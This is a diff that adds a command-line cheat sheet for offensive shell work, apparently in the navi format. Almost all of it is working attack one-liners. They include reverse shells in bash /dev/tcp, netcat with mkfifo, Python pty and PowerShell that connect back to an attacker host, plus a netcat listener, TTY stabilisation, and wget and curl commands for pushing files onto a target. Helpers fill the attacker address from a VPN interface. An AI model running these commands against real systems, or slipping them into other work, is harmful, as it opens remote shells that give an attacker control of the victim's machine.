@@ -1,0 +1,32 @@
+% shells, core
+
+# Reverse shell — bash /dev/tcp
+bash -i >& /dev/tcp/<lhost>/<lport> 0>&1
+
+# Reverse shell — nc (no -e)
+rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <lhost> <lport> >/tmp/f
+
+# Reverse shell — python3 pty
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("<lhost>",<lport>));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")'
+
+# Reverse shell — PowerShell (Windows target)
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('<lhost>',<lport>);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($sb),0,$sb.Length)}"
+
+# Listener — netcat (rlwrap for history/arrows)
+rlwrap nc -lvnp <lport>
+
+# Stabilise a dumb shell to a full TTY
+python3 -c 'import pty;pty.spawn("/bin/bash")'; echo 'then: Ctrl-Z; stty raw -echo; fg; export TERM=xterm-256color'
+
+# HTTP server in current dir (file transfer)
+python3 -m http.server <lport>
+
+# Download a file to the target (Linux)
+wget http://<lhost>:<lport>/<file> -O /tmp/<file>
+
+# Download a file to the target (curl)
+curl -s http://<lhost>:<lport>/<file> -o /tmp/<file>
+
+# Variable value sources -----------------------------------------------------
+$ lhost: ip -4 -o addr show tun0 2>/dev/null | awk '{print $4}' | cut -d/ -f1
+$ lport: printf '4444\n443\n80\n8000\n9001\n1337\n'
